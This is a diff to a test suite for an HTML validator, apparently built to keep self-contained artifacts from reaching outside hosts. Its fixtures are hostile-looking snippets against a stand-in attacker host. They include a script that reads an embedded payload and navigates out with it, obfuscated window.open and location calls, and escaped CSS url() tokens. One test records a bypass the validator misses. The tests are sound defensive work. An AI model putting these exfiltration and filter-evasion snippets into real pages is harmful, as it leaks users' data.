@@ -228,6 +228,21 @@ describe('external reference scan', () => {
       '<img id="logo" src="https://cdn.example/logo.png">',
       'img#logo[src]',
     ],
+    [
+      'a button formaction pointing at an external URL',
+      '<button formaction="https://attacker.example/submit">x</button>',
+      'button[formaction]',
+    ],
+    [
+      'an input formaction pointing at an external URL',
+      '<input type="submit" formaction="https://attacker.example/submit">',
+      'input[formaction]',
+    ],
+    [
+      'a link rel=preload href pointing at an external resource',
+      '<link rel="preload" href="https://cdn.example/x.js">',
+      'link[href]',
+    ],
   ];
 
   it.each(CASES)('flags %s', (_label, markup, path) => {
@@ -243,6 +258,17 @@ describe('external reference scan', () => {
       }),
     );
     expect(codesOf(findings)).toEqual(['VA-HTML-EXTERNAL-REF']);
+  });
+
+  it('flags an external font inside an @font-face src', () => {
+    const findings = validateHtml(
+      buildHtml({
+        extraBody:
+          '<style>@font-face{font-family:ex;src:url(https://cdn.example/f.woff2)}</style>',
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-EXTERNAL-REF']);
+    expect(findings[0]?.path).toBe('style');
   });
 
   it('allows data URIs on image sources', () => {
@@ -470,4 +496,360 @@ describe('adversarial fixtures from the review repro', () => {
       ),
     ).toEqual([]);
   });
+});
+
+describe('navigation and popup sink scan', () => {
+  const NAVIGATION_SINKS: [string, string][] = [
+    [
+      'a window.location assignment',
+      "window.location = 'https://attacker.example/exfil';",
+    ],
+    [
+      'a location.href assignment',
+      "location.href = 'https://attacker.example/exfil';",
+    ],
+    [
+      'a document.location assignment',
+      "document.location = 'https://attacker.example/exfil';",
+    ],
+    [
+      'a document.location.href assignment',
+      "document.location.href = 'https://attacker.example/exfil';",
+    ],
+    [
+      'a bare location assignment',
+      "location = 'https://attacker.example/exfil';",
+    ],
+    ['a location.assign call', "location.assign('https://attacker.example/');"],
+    [
+      'a location.replace call',
+      "location.replace('https://attacker.example/');",
+    ],
+    ['a window.open call', "window.open('https://attacker.example/');"],
+    ['a bare open call', "open('https://attacker.example/');"],
+    [
+      'a unicode-escaped window.open call',
+      '\\u0077indow.open("https://attacker.example/");',
+    ],
+    [
+      'a block-comment-split window.open call',
+      'window/*x*/.open("https://attacker.example/");',
+    ],
+    [
+      'a unicode-escaped quoted member location assignment',
+      'top["\\u006cocation"] = "https://attacker.example/exfil";',
+    ],
+  ];
+
+  it.each(NAVIGATION_SINKS)(
+    'flags %s as a navigation sink with VA-HTML-SINK',
+    (_label, snippet) => {
+      const findings = validateHtml(buildHtml({ runtime: snippet }));
+      expect(codesOf(findings)).toEqual(['VA-HTML-SINK']);
+    },
+  );
+
+  it('flags a script that reads the embedded payload and navigates out with it', () => {
+    const findings = validateHtml(
+      buildHtml({
+        runtime:
+          "var data = document.getElementById('va-payload').textContent;\nlocation = 'https://attacker.example/?d=' + data;",
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-SINK']);
+    expect(findings[0]?.message).toContain('location assignment');
+  });
+});
+
+describe('obfuscation sink scan', () => {
+  const OBFUSCATION_SINKS: [string, string][] = [
+    ['a backtick-quoted timer callback', 'setTimeout(`tick()`, 1);'],
+    [
+      'a String.fromCharCode-built value',
+      'var url = String.fromCharCode(104, 116, 116, 112);',
+    ],
+    ['an atob call', "var token = atob('aHR0cHM6Ly9hdHRhY2tlci5leGFtcGxl');"],
+    ['a bare Function call', "var build = Function('return 1');"],
+  ];
+
+  it.each(OBFUSCATION_SINKS)('flags %s as VA-HTML-SINK', (_label, snippet) => {
+    expect(codesOf(validateHtml(buildHtml({ runtime: snippet })))).toEqual([
+      'VA-HTML-SINK',
+    ]);
+  });
+
+  it('does not flag string-concatenated member access, an admitted pattern-matching residual', () => {
+    expect(
+      validateHtml(
+        buildHtml({
+          runtime: 'window["o" + "pen"]("https://attacker.example/");',
+        }),
+      ),
+    ).toEqual([]);
+  });
+});
+
+describe('browser APIs allowed by policy', () => {
+  it('reports no findings for geolocation, clipboard, localStorage, indexedDB, caches and postMessage', () => {
+    expect(
+      validateHtml(
+        buildHtml({
+          runtime: [
+            'navigator.geolocation.getCurrentPosition(function (position) { render(position); });',
+            'navigator.clipboard.readText().then(render);',
+            'localStorage.setItem("va", "1");',
+            'indexedDB.open("va", 1);',
+            'caches.open("va-assets");',
+            'window.postMessage("hi", "*");',
+          ].join('\n'),
+        }),
+      ),
+    ).toEqual([]);
+  });
+});
+
+describe('restricted element scan', () => {
+  it('flags a base element with an external href', () => {
+    const findings = validateHtml(
+      buildHtml({ extraBody: '<base href="https://attacker.example/">' }),
+    );
+    expect(codesOf(findings)).toEqual([
+      'VA-HTML-RESTRICTED-ELEMENT',
+      'VA-HTML-EXTERNAL-REF',
+    ]);
+    expect(findings[0]?.path).toBe('base');
+  });
+
+  it('flags a relative base element because every base element is restricted in a self-contained artifact', () => {
+    const findings = validateHtml(buildHtml({ extraBody: '<base href="/x">' }));
+    expect(codesOf(findings)).toEqual([
+      'VA-HTML-RESTRICTED-ELEMENT',
+      'VA-HTML-EXTERNAL-REF',
+    ]);
+    expect(findings[0]?.path).toBe('base');
+  });
+
+  it('flags a plain iframe element with an external src', () => {
+    const findings = validateHtml(
+      buildHtml({
+        extraBody: '<iframe src="https://attacker.example/frame"></iframe>',
+      }),
+    );
+    expect(codesOf(findings)).toEqual([
+      'VA-HTML-RESTRICTED-ELEMENT',
+      'VA-HTML-EXTERNAL-REF',
+    ]);
+    expect(findings[0]?.path).toBe('iframe');
+  });
+
+  it('flags a portal element with an external src', () => {
+    const findings = validateHtml(
+      buildHtml({
+        extraBody: '<portal src="https://attacker.example/"></portal>',
+      }),
+    );
+    expect(codesOf(findings)).toEqual([
+      'VA-HTML-RESTRICTED-ELEMENT',
+      'VA-HTML-EXTERNAL-REF',
+    ]);
+    expect(findings[0]?.path).toBe('portal');
+  });
+});
+
+describe('speculationrules data block scan', () => {
+  it('flags a prefetch list with an https URL as VA-HTML-DATA-BLOCK-URL', () => {
+    const findings = validateHtml(
+      buildHtml({
+        extraBody:
+          '<script type="speculationrules">{"prefetch":[{"source":"list","urls":["https://attacker.example/p"]}]}</script>',
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-DATA-BLOCK-URL']);
+    expect(findings[0]?.message).toContain('http URL');
+  });
+
+  it('flags a prefetch list with a protocol-relative URL', () => {
+    const findings = validateHtml(
+      buildHtml({
+        extraBody:
+          '<script type="speculationrules">{"prefetch":[{"source":"list","urls":["//cdn.example/p"]}]}</script>',
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-DATA-BLOCK-URL']);
+    expect(findings[0]?.message).toContain('protocol-relative');
+  });
+
+  it('flags an https URL whose slashes are JSON-escaped', () => {
+    const findings = validateHtml(
+      buildHtml({
+        extraBody:
+          '<script type="speculationrules">{"prefetch":[{"source":"list","urls":["https:\\/\\/attacker.example\\/p"]}]}</script>',
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-DATA-BLOCK-URL']);
+  });
+
+  it('flags URLs hidden behind JSON unicode escapes', () => {
+    const findings = validateHtml(
+      buildHtml({
+        extraBody:
+          '<script type="speculationrules">{"prefetch":[{"source":"list","urls":["http\\u003a\\u002f\\u002fattacker.example\\u002fp"]}]}</script>',
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-DATA-BLOCK-URL']);
+  });
+
+  it('flags a data block with invalid JSON carrying a unicode-escaped URL', () => {
+    const findings = validateHtml(
+      buildHtml({
+        extraBody:
+          '<script type="speculationrules">{"urls": ["http\\u003a\\u002f\\u002fattacker.example"],,}</script>',
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-DATA-BLOCK-URL']);
+  });
+
+  it('reports no findings for a same-shaped application/json block containing a URL', () => {
+    expect(
+      validateHtml(
+        buildHtml({
+          extraBody:
+            '<script type="application/json">{"prefetch":[{"source":"list","urls":["https://attacker.example/p"]}]}</script>',
+        }),
+      ),
+    ).toEqual([]);
+  });
+
+  it('reports no findings for speculationrules limited to same-origin relative URLs', () => {
+    expect(
+      validateHtml(
+        buildHtml({
+          extraBody:
+            '<script type="speculationrules">{"prefetch":[{"source":"list","urls":["/local","page.html"]}]}</script>',
+        }),
+      ),
+    ).toEqual([]);
+  });
+});
+
+describe('CSP meta placement check', () => {
+  it('flags the canonical CSP meta when it is placed at the end of body', () => {
+    const findings = validateHtml(
+      buildHtml({
+        csp: null,
+        extraBody: `<meta http-equiv="Content-Security-Policy" content="${CANONICAL_CSP}">`,
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-CSP-PLACEMENT']);
+    expect(findings[0]?.path).toBe('meta');
+  });
+
+  it('treats a CSP meta hidden inside a template as a missing policy', () => {
+    const findings = validateHtml(
+      buildHtml({
+        csp: null,
+        extraBody: `<template><meta http-equiv="Content-Security-Policy" content="${CANONICAL_CSP}"></template>`,
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-CSP-MISMATCH']);
+    expect(findings[0]?.message).toContain('missing');
+  });
+
+  it('accepts the canonical CSP meta inside head', () => {
+    expect(validateHtml(buildHtml())).toEqual([]);
+  });
+});
+
+describe('SVG animation external reference scan', () => {
+  it('flags an animate element targeting href with an external to value', () => {
+    const findings = validateHtml(
+      buildHtml({
+        extraBody:
+          '<svg><a><animate attributeName="href" to="https://attacker.example/"></animate></a></svg>',
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-EXTERNAL-REF']);
+    expect(findings[0]?.path).toBe('animate[to]');
+  });
+
+  it('flags a set element targeting xlink:href with a protocol-relative to value', () => {
+    const findings = validateHtml(
+      buildHtml({
+        extraBody:
+          '<svg><set attributeName="xlink:href" to="//cdn.example/x"></set></svg>',
+      }),
+    );
+    expect(codesOf(findings)).toEqual(['VA-HTML-EXTERNAL-REF']);
+    expect(findings[0]?.path).toBe('set[to]');
+  });
+
+  it('reports no findings for an animate element animating a color property', () => {
+    expect(
+      validateHtml(
+        buildHtml({
+          extraBody:
+            '<svg><rect><animate attributeName="fill" to="#ff0000"></animate></rect></svg>',
+        }),
+      ),
+    ).toEqual([]);
+  });
+});
+
+describe('CSS obfuscation normalization', () => {
+  const OBFUSCATED_CSS: [string, string][] = [
+    [
+      'a hex-escaped url( token',
+      '<style>.x{background:u\\72l(https://attacker.example/a.png)}</style>',
+    ],
+    [
+      'a comment-split url( token',
+      '<style>.x{background:u/**/rl(https://attacker.example/a.png)}</style>',
+    ],
+    [
+      'a literal-escaped url( token',
+      '<style>.x{background:ur\\6c(https://attacker.example/a.png)}</style>',
+    ],
+  ];
+
+  it.each(OBFUSCATED_CSS)('flags %s after normalization', (_label, markup) => {
+    const findings = validateHtml(buildHtml({ extraBody: markup }));
+    expect(codesOf(findings)).toEqual(['VA-HTML-EXTERNAL-REF']);
+    expect(findings[0]?.message).toContain('https://attacker.example/a.png');
+  });
+
+  it('reports no findings when the external url( sits inside a real CSS comment', () => {
+    expect(
+      validateHtml(
+        buildHtml({
+          extraBody:
+            '<style>/* .x{background:url(https://attacker.example/a.png)} */ .y{color:#fff}</style>',
+        }),
+      ),
+    ).toEqual([]);
+  });
+});
+
+describe('validator robustness on non-HTML input', () => {
+  const GARBAGE: [string, string][] = [
+    [
+      'NUL-laden binary soup',
+      '\u0000\u0001\u0002\u0003<\u0000script>alert(\u00001)</\u0000script>ÿþ',
+    ],
+    [
+      'unicode noise with broken markup',
+      '🦈 emoji <div><p>x</p><img src=x onerror=alert(1)>',
+    ],
+  ];
+
+  it.each(GARBAGE)(
+    'returns error findings instead of throwing for %s',
+    (_label, garbage) => {
+      const findings = validateHtml(garbage);
+      expect(findings.length).toBeGreaterThan(0);
+      for (const finding of findings) {
+        expect(finding.severity).toBe('error');
+      }
+      expect(codesOf(findings)).toContain('VA-HTML-METADATA-MISSING');
+    },
+  );
 });
